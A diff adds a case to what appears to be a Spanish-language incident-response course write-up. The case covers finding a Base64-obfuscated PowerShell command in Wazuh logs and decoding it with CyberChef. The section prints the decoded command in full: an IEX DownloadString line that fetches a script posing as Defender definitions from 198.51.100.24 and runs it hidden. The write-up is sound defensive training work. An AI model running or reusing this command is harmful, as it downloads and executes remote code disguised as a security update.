@@ -159,6 +159,16 @@ Este módulo aborda la gestión integral de alertas e incidentes de seguridad de
 ![Consulta WHOIS en VirusTotal mostrando la ciudad Los Angeles para la IP 198.x.x.x](./Evidencias/09-virustotal-whois-los-angeles1.png)
 
 ![Segunda evidencia complementaria del Caso 9](./Evidencias/09-virustotal-whois-los-angeles2.png)
+
+### Caso 10: Decodificación de comando PowerShell ofuscado (Base64) y extracción de infraestructura C2 (`198.51.100.24`)
+
+* **Fuente analizada:** Registros exportados desde **Wazuh** (`logs-wazuh.zip`) y herramienta de análisis **CyberChef**.
+* **Análisis técnico:** Se inspeccionaron los registros contenidos en **`logs-wazuh.zip`** hasta localizar la ejecución de un comando de **PowerShell** codificado en **Base64** (`-EncodedCommand` / `-enc`), técnica utilizada frecuentemente para evadir detecciones basadas en firmas de texto plano (**MITRE ATT&CK `T1059.001`** — *Command and Scripting Interpreter: PowerShell* y **`T1027`** — *Obfuscated Files or Information*). Se extrajo la cadena codificada (`SUVYIChOZXctT2JqZWN0...`) y se decodificó mediante la receta **From Base64** en **CyberChef**, revelando la siguiente instrucción maliciosa en texto claro:
+
+  ```powershell
+  IEX (New-Object System.Net.WebClient).DownloadString('[http://198.51.100.24/defender/deploy-definitions.ps1](http://198.51.100.24/defender/deploy-definitions.ps1)'); Start-Process powershell -ArgumentList '-NoProfile -WindowStyle Hidden -File C:\Windows\Temp\deploy-definitions.ps1'
+![Registro del comando PowerShell codificado en logs-wazuh.zip](./Evidencias/10-wazuh-log-powershell-1.png)
+![Decodificación del comando PowerShell en Base64 mediante CyberChef mostrando la IP 198.51.100.24](./Evidencias/10-wazuh-log-powershell-2.png)
 ---
 
 ## 12. Conocimientos adquiridos
